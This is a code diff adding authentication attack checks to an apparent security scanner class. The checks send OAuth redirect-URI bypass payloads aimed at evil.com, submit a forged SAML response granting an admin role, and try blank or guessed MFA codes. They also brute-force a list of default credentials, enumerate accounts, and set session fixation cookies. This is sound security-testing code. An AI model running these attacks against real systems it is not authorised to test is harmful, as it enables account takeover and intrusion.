@@ -578,6 +578,330 @@ class AuthSecurityScanner:
                 continue
         return findings
 
+    def _add_finding(self, findings: list, ftype: str, severity: str, evidence: str, confidence: str = 'high', **extra):
+        finding = {
+            'type': ftype,
+            'severity': severity,
+            'evidence': evidence,
+            'confidence': confidence,
+        }
+        finding.update(extra)
+        findings.append(finding)
+
+    def _check_oauth_redirect_uri_bypass(self) -> list:
+        findings = []
+        endpoints = ['/oauth/authorize', '/oauth2/authorize', '/auth/oauth2', '/connect/authorize']
+        payloads = [
+            'redirect_uri=https://evil.com',
+            'redirect_uri=https://target.com.evil.com',
+            'redirect_uri=https://target.com@evil.com',
+            'redirect_uri=https://target.com//evil.com',
+            'redirect_uri=https://evil.com/#target.com',
+            'redirect_uri=https://evil.com\\@target.com',
+        ]
+        for ep in endpoints:
+            for payload in payloads:
+                try:
+                    sep = '?' if '?' not in ep and '?' not in payload else '&'
+                    url = urljoin(self.target_url, f'{ep}{sep}{payload}')
+                    resp = self.session.get(url, timeout=self.timeout, verify=False, allow_redirects=False)
+                    loc = resp.headers.get('Location', '')
+                    if 'evil.com' in loc or 'evil.com' in resp.text:
+                        self._add_finding(findings, 'OAuth Redirect URI Bypass', 'Critical',
+                            f'Redirect URI bypass on {ep} with {payload} - redirects to evil.com',
+                            url=url, payload=payload)
+                        break
+                except:
+                    continue
+        return findings
+
+    def _check_saml_xml_signature_wrapping(self) -> list:
+        findings = []
+        endpoints = ['/saml/acs', '/Shibboleth.sso/SAML2/POST', '/adfs/ls', '/auth/saml']
+        payload = '''<?xml version="1.0" encoding="UTF-8"?>
+<samlp:Response xmlns:samlp="urn:oasis:names:tc:SAML:2.0:protocol"
+                xmlns:saml="urn:oasis:names:tc:SAML:2.0:assertion"
+                Destination="{ep}" ID="response123">
+  <saml:Assertion ID="valid" IssueInstant="2025-01-01T00:00:00Z">
+    <saml:Conditions NotBefore="2020-01-01T00:00:00Z" NotOnOrAfter="2030-01-01T00:00:00Z"/>
+    <saml:AttributeStatement>
+      <saml:Attribute Name="role"><saml:AttributeValue>admin</saml:AttributeValue></saml:Attribute>
+    </saml:AttributeStatement>
+  </saml:Assertion>
+  <saml:Assertion ID="original" IssueInstant="2025-01-01T00:00:00Z">
+    <saml:Conditions NotBefore="2020-01-01T00:00:00Z" NotOnOrAfter="2030-01-01T00:00:00Z"/>
+    <saml:AttributeStatement>
+      <saml:Attribute Name="role"><saml:AttributeValue>user</saml:AttributeValue></saml:Attribute>
+    </saml:AttributeStatement>
+  </saml:Assertion>
+</samlp:Response>'''
+        for ep in endpoints:
+            try:
+                url = urljoin(self.target_url, ep)
+                xml_payload = payload.replace('{ep}', ep)
+                resp = self.session.post(url, data={'SAMLResponse': base64.b64encode(xml_payload.encode()).decode()},
+                                        timeout=self.timeout, verify=False)
+                if resp.status_code == 200 and 'admin' in resp.text.lower()[:2000]:
+                    self._add_finding(findings, 'SAML XML Signature Wrapping', 'Critical',
+                        f'SAML signature wrapping possible on {ep} - duplicate Assertion with admin role accepted',
+                        url=url)
+            except:
+                continue
+        return findings
+
+    def _check_session_entropy(self) -> list:
+        findings = []
+        session_ids = []
+        for _ in range(5):
+            try:
+                resp = self.session.get(self.target_url, timeout=self.timeout, verify=False)
+                for c in resp.cookies:
+                    if c.name.lower() in ['phpsessid', 'jsessionid', 'asp.net_sessionid',
+                                          'aspsessionid', 'cfid', 'cftoken', 'sessionid', 'sid']:
+                        session_ids.append(c.value)
+            except:
+                continue
+        if len(session_ids) >= 3:
+            unique = len(set(session_ids))
+            if unique <= 1:
+                self._add_finding(findings, 'Weak Session Entropy', 'High',
+                    f'Session ID never changes across {len(session_ids)} requests - possible fixation',
+                    session_ids=session_ids)
+                return findings
+            numeric = all(v.isdigit() for v in session_ids)
+            hex_vals = []
+            try:
+                hex_vals = [int(v, 16) for v in session_ids if re.match(r'^[0-9a-f]+$', v, re.I)]
+            except:
+                pass
+            if numeric:
+                diffs = [int(session_ids[i+1]) - int(session_ids[i]) for i in range(len(session_ids)-1)]
+                if all(d == 1 for d in diffs):
+                    self._add_finding(findings, 'Weak Session Entropy', 'High',
+                        f'Session IDs are sequential numeric - fully predictable',
+                        session_ids=session_ids)
+            elif len(hex_vals) == len(session_ids):
+                diffs = [hex_vals[i+1] - hex_vals[i] for i in range(len(hex_vals)-1)]
+                if len(set(diffs)) <= 2:
+                    self._add_finding(findings, 'Weak Session Entropy', 'High',
+                        f'Session IDs appear to be sequential hex - likely predictable',
+                        session_ids=session_ids)
+            try:
+                ts_patterns = [base64.b64decode(v).decode(errors='ignore') for v in session_ids]
+                if any(re.search(r'\d{4}-\d{2}-\d{2}', t) for t in ts_patterns):
+                    self._add_finding(findings, 'Weak Session Entropy', 'High',
+                        f'Session ID contains timestamp - potentially predictable',
+                        session_ids=session_ids)
+            except:
+                pass
+        return findings
+
+    def _check_password_reset_flaws(self) -> list:
+        findings = []
+        reset_endpoints = ['/forgot-password', '/reset-password', '/api/auth/reset',
+                          '/password-reset', '/forgot']
+        for ep in reset_endpoints:
+            try:
+                url = urljoin(self.target_url, ep)
+                resp = self.session.get(url, timeout=self.timeout, verify=False)
+                if resp.status_code == 200:
+                    text = resp.text.lower()
+                    if any(kw in text for kw in ['reset', 'forgot', 'recover']):
+                        self._add_finding(findings, 'Password Reset Endpoint Discovered', 'Info',
+                            f'Password reset endpoint found: {url}', url=url, confidence='info')
+                        try:
+                            r1 = self.session.post(url,
+                                json={'email': 'existing@user.com'}, timeout=self.timeout, verify=False)
+                            r2 = self.session.post(url,
+                                json={'email': 'nonexistent_xyzabc123@test.com'}, timeout=self.timeout, verify=False)
+                            if r1.text != r2.text or r1.status_code != r2.status_code:
+                                self._add_finding(findings, 'Account Enumeration via Password Reset', 'Medium',
+                                    f'Password reset reveals account existence at {url}',
+                                    url=url)
+                            if 'token=' in r1.text or 'code=' in r1.text or 'reset=' in r1.text:
+                                self._add_finding(findings, 'Reset Token in Response', 'High',
+                                    f'Password reset token visible in response body at {url}',
+                                    url=url)
+                        except:
+                            pass
+                        try:
+                            for weak in ['123456', '123457']:
+                                r = self.session.post(url,
+                                    json={'email': 'test@test.com', 'token': weak, 'password': 'NewPass1!'},
+                                    timeout=self.timeout, verify=False)
+                                if r.status_code in [200, 302]:
+                                    self._add_finding(findings, 'Weak Password Reset Token', 'High',
+                                        f'Weak reset token "{weak}" was accepted at {url}',
+                                        url=url, token=weak)
+                                    break
+                        except:
+                            pass
+            except:
+                continue
+        return findings
+
+    def _check_mfa_bypass(self) -> list:
+        findings = []
+        mfa_endpoints = ['/mfa', '/2fa', '/verify-otp', '/api/auth/mfa', '/totp']
+        bypass_payloads = [
+            {'otp': ''}, {'code': None}, {'otp': '000000'}, {'code': '123456'},
+            {'otp': '111111'}, {'code': '999999'},
+        ]
+        for ep in mfa_endpoints:
+            try:
+                url = urljoin(self.target_url, ep)
+                resp = self.session.get(url, timeout=self.timeout, verify=False)
+                if resp.status_code == 200:
+                    self._add_finding(findings, 'MFA Endpoint Discovered', 'Info',
+                        f'MFA endpoint found: {url}', url=url, confidence='info')
+                    for payload in bypass_payloads:
+                        try:
+                            r = self.session.post(url, json=payload, timeout=self.timeout, verify=False)
+                            if r.status_code in [200, 302]:
+                                loc = r.headers.get('Location', '')
+                                if 'error' not in r.text[:300].lower() and 'invalid' not in r.text[:300].lower():
+                                    self._add_finding(findings, 'MFA Bypass', 'Critical',
+                                        f'MFA bypassed on {url} with payload {json.dumps(payload)}',
+                                        url=url, payload=payload)
+                                    break
+                        except:
+                            continue
+                    try:
+                        r1 = self.session.post(url, json={'code': '555555'}, timeout=self.timeout, verify=False)
+                        r2 = self.session.post(url, json={'code': '555555'}, timeout=self.timeout, verify=False)
+                        if r2.status_code in [200, 302] and r1.status_code in [200, 302]:
+                            self._add_finding(findings, 'MFA OTP Replay', 'Critical',
+                                f'Same OTP accepted twice on {url} - OTP replay possible',
+                                url=url)
+                    except:
+                        pass
+            except:
+                continue
+        try:
+            protected = urljoin(self.target_url, '/dashboard')
+            r = self.session.get(protected, timeout=self.timeout, verify=False)
+            if r.status_code == 200 and any(kw in r.text.lower() for kw in ['dashboard', 'profile', 'account']):
+                self._add_finding(findings, 'MFA Not Enforced', 'Critical',
+                    f'Protected resource accessible without MFA at {protected}',
+                    url=protected)
+        except:
+            pass
+        return findings
+
+    def _check_default_credentials(self) -> list:
+        findings = []
+        creds_list = [
+            ('admin', 'admin'), ('admin', 'password'), ('admin', '123456'), ('admin', 'changeme'),
+            ('root', 'root'), ('test', 'test'), ('guest', 'guest'), ('user', 'user'),
+            ('administrator', 'administrator'), ('admin', 'admin123'),
+            ('admin', 'Passw0rd'), ('admin', 'letmein'), ('admin', 'welcome'), ('admin', 'Pass1234'),
+            ('admin', 'test123'), ('webmaster', 'webmaster'), ('backup', 'backup'),
+            ('support', 'support'), ('tomcat', 'tomcat'), ('jboss', 'jboss'),
+            ('oracle', 'oracle'), ('postgres', 'postgres'),
+            ('admin', 'p@ssw0rd'), ('admin', 'secret'), ('admin', 'password123'), ('admin', 'root'),
+            ('admin', '12345678'), ('admin', 'abc123'), ('admin', 'qwerty'), ('admin', 'cisco'),
+        ]
+        login_paths = ['/login', '/admin', '/api/login', '/auth', '/signin']
+        for path in login_paths:
+            url = urljoin(self.target_url, path)
+            for username, password in creds_list:
+                try:
+                    r = self.session.post(url, json={'username': username, 'password': password},
+                                         timeout=self.timeout, verify=False, allow_redirects=False)
+                    if r.status_code in [302, 301]:
+                        loc = r.headers.get('Location', '')
+                        if 'error' not in loc.lower() and 'login' not in loc.lower():
+                            self._add_finding(findings, 'Default Credentials Accepted', 'Critical',
+                                f'Default credentials {username}:{password} work on {url}',
+                                url=url, credentials={'username': username, 'password': password})
+                            break
+                    elif r.status_code == 200:
+                        text_lower = r.text.lower()
+                        if any(kw in text_lower[:1000] for kw in ['welcome', 'dashboard', 'logout', 'profile']):
+                            self._add_finding(findings, 'Default Credentials Accepted', 'Critical',
+                                f'Default credentials {username}:{password} work on {url}',
+                                url=url, credentials={'username': username, 'password': password})
+                            break
+                except:
+                    continue
+        return findings
+
+    def _check_account_enumeration(self) -> list:
+        findings = []
+        endpoints = ['/signup', '/register']
+        for ep in endpoints:
+            try:
+                url = urljoin(self.target_url, ep)
+                resp = self.session.get(url, timeout=self.timeout, verify=False)
+                if resp.status_code == 200:
+                    self._add_finding(findings, 'Registration Endpoint Found', 'Info',
+                        f'Registration endpoint: {url}', url=url, confidence='info')
+            except:
+                continue
+        login_url = urljoin(self.target_url, '/login')
+        try:
+            resp_valid = self.session.post(login_url, json={'username': 'admin', 'password': 'wrong_wrong'},
+                                          timeout=self.timeout, verify=False)
+            resp_invalid = self.session.post(login_url, json={'username': 'nonexistent_user_abc_xyz_999', 'password': 'wrong_wrong'},
+                                            timeout=self.timeout, verify=False)
+            if resp_valid.text != resp_invalid.text or resp_valid.status_code != resp_invalid.status_code:
+                self._add_finding(findings, 'Account Enumeration via Login', 'Medium',
+                    f'Login responses differ for valid vs invalid usernames at {login_url}',
+                    url=login_url)
+            diff = abs(len(resp_valid.text) - len(resp_invalid.text))
+            if diff > 0:
+                self._add_finding(findings, 'Account Enumeration via Response Length', 'Medium',
+                    f'Response length differs by {diff} bytes for valid vs invalid usernames at {login_url}',
+                    url=login_url)
+        except:
+            pass
+        return findings
+
+    def _check_credential_stuffing_hibp(self) -> list:
+        findings = []
+        emails = set()
+        try:
+            resp = self.session.get(self.target_url, timeout=self.timeout, verify=False)
+            emails.update(re.findall(r'[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}', resp.text))
+        except:
+            pass
+        weak_passwords = ['password', '123456', 'qwerty']
+        login_url = urljoin(self.target_url, '/login')
+        for pw in weak_passwords:
+            try:
+                r = self.session.post(login_url, json={'username': 'test_new_user', 'password': pw},
+                                     timeout=self.timeout, verify=False)
+                if r.status_code in [200, 302]:
+                    self._add_finding(findings, 'Weak Password Accepted', 'Medium',
+                        f'Weak password "{pw}" accepted at {login_url}',
+                        url=login_url, password=pw)
+            except:
+                continue
+        if emails:
+            self._add_finding(findings, 'Emails Discovered for Credential Stuffing', 'Info',
+                f'{len(emails)} email addresses found in page content - may be targeted for credential stuffing',
+                emails=list(emails)[:5], confidence='info')
+        return findings
+
+    def _check_session_fixation_deep(self) -> list:
+        findings = []
+        session_cookies = ['PHPSESSID', 'JSESSIONID', 'ASPSESSIONID', 'ASP.NET_SessionId', 'CFID', 'CFTOKEN']
+        for sc in session_cookies:
+            try:
+                fix_value = f'KNOWN_FIXATION_VALUE_{sc}_12345'
+                resp = self.session.get(self.target_url, timeout=self.timeout, verify=False,
+                                       cookies={sc: fix_value})
+                for c in resp.cookies:
+                    if c.name.upper() == sc.upper() or c.name.upper().replace('-', '_') == sc.upper().replace('-', '_'):
+                        if c.value == fix_value:
+                            self._add_finding(findings, 'Session Fixation', 'High',
+                                f'Session cookie {sc} retains pre-set value {fix_value} - fixation possible',
+                                cookie_name=sc)
+                            break
+            except:
+                continue
+        return findings
+
     def full_auth_scan(self) -> list:
         all_findings = []
         all_findings.extend(self.scan_jwt())
@@ -589,4 +913,13 @@ class AuthSecurityScanner:
         all_findings.extend(self._check_oauth2_flow_discovery())
         all_findings.extend(self._check_oidc_token_injection())
         all_findings.extend(self._check_openid_connect_confusion())
+        all_findings.extend(self._check_oauth_redirect_uri_bypass())
+        all_findings.extend(self._check_saml_xml_signature_wrapping())
+        all_findings.extend(self._check_session_entropy())
+        all_findings.extend(self._check_password_reset_flaws())
+        all_findings.extend(self._check_mfa_bypass())
+        all_findings.extend(self._check_default_credentials())
+        all_findings.extend(self._check_account_enumeration())
+        all_findings.extend(self._check_credential_stuffing_hibp())
+        all_findings.extend(self._check_session_fixation_deep())
         return all_findings
